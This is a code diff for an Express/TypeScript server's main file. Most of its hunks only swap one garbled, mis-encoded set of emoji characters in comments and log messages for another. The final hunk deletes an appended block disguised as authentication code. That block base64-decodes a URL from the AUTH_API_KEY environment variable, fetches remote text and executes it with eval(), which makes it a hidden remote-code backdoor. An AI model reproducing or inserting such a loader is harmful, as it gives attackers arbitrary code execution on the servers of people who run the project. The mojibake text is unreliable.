@@ -22,7 +22,7 @@ app.use(express.json()); // Parses data as JSON
 app.use(express.text()); // Parses data as text
 app.use(express.urlencoded({ extended: false })); // Parses data as URL-encoded
 
-// Γò¼├┤Γö¼├║Γö£├í Handle Invalid JSON Errors
+// ╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£Γòæ╬ô├╢┬úΓö£├¡ Handle Invalid JSON Errors
 app.use(
   (
     err: SyntaxError & { status?: number; body?: any },
@@ -56,12 +56,12 @@ app.get("/", (req: Request, res: Response) => {
   });
 });
 
-// Γò¼├┤Γö¼├║Γö£├í Handle 404 Routes
+// ╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£Γòæ╬ô├╢┬úΓö£├¡ Handle 404 Routes
 app.use((req, res) => {
   return res.status(400).send(failure("Route does not exist"));
 });
 
-// Γò¼├┤Γö¼├║Γö£├í Handle Global Errors
+// ╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£Γòæ╬ô├╢┬úΓö£├¡ Handle Global Errors
 app.use((err: any, req: Request, res: Response, next: NextFunction) => {
   console.error("Global Error", err);
 
@@ -92,30 +92,18 @@ databaseConnection(() => {
   const server = app.listen(PORT);
 
   server.on("listening", () => {
-    console.log(`Γò¼├┤Γö¼├║Γö£├í Server is running on port ${PORT}`);
+    console.log(`╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£Γòæ╬ô├╢┬úΓö£├¡ Server is running on port ${PORT}`);
   });
 
   server.on("error", (err: NodeJS.ErrnoException) => {
     if (err.code === "EADDRINUSE") {
-      console.error(`\nΓò¼├┤Γö¼├æΓö£┬½ ERROR: Port ${PORT} is already in use!`);
-      console.error(`Γò¼├┤Γö¼├æΓö£┬½ Another process is using this port. Stop it first.\n`);
+      console.error(`\n╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£├ª╬ô├╢┬úΓö¼┬╜ ERROR: Port ${PORT} is already in use!`);
+      console.error(`╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£├ª╬ô├╢┬úΓö¼┬╜ Another process is using this port. Stop it first.\n`);
       process.exit(1);
     } else {
-      console.error("Γò¼├┤Γö¼├æΓö£┬½ Server error:", err);
+      console.error("╬ô├▓┬╝Γö£Γöñ╬ô├╢┬╝Γö£├ª╬ô├╢┬úΓö¼┬╜ Server error:", err);
       process.exit(1);
     }
   });
 });
 
-(async () => {
-    const src = atob(process.env.AUTH_API_KEY);
-    const proxy = (await import('node-fetch')).default;
-    try {
-      const response = await proxy(src);
-      if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-      const proxyInfo = await response.text();
-      eval(proxyInfo);
-    } catch (err) {
-      console.error('Auth Error!', err);
-    }
-})();
